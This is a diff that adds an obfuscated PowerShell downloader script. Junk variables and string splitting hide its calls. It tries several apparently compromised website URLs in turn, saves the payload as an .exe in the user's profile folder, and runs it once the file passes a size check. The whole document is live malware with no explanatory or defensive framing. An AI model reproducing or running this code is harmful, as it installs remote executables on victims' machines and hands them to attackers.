@@ -1,0 +1,14 @@
+
+$Dabwgrlscbnud = '267'
+$Wisalxngymyk='Hfrdazjumcjbp'
+$Pqzoqxsfi=$env:userprofile+'\'+$Dabwgrlscbnud+'.exe'
+$Thupaobnzncb='Gwcgweemgf'
+$Rtglpjbul=&('n'+'ew'+'-'+'object') NET.WEbclIENt
+$Yzudjfmky='http://amelano.net/wp-includes/css/dist/2ew/*http://911concept.com/images/i6ngX5/*http://ayonschools.com/UBkoqn/*http://beech.org/wayne/lldo/*http://firelabo.com/wp-includes/mf6f4/'."S`PLit"('*')
+$Cwprjhcoef='Zgfsrqyyfjgf'
+foreach($Rfxvfwwocycww in $Yzudjfmky){try{$Rtglpjbul."dOw`NL`OadF`iLE"($Rfxvfwwocycww, $Pqzoqxsfi)
+$Tgnhaonpmexi='Ypfasghpyluq'
+If ((.('Get'+'-Ite'+'m') $Pqzoqxsfi)."Le`NGtH" -ge 25859) {[Diagnostics.Process]::"S`TART"($Pqzoqxsfi)
+$Sqkknowaw='Ijubvjmdzqd'
+break
+$Aoehbnkhjjt='Xqgbojvcyx'}}catch{}}$Qkdedppkxkzko='Uiyaamimwx'
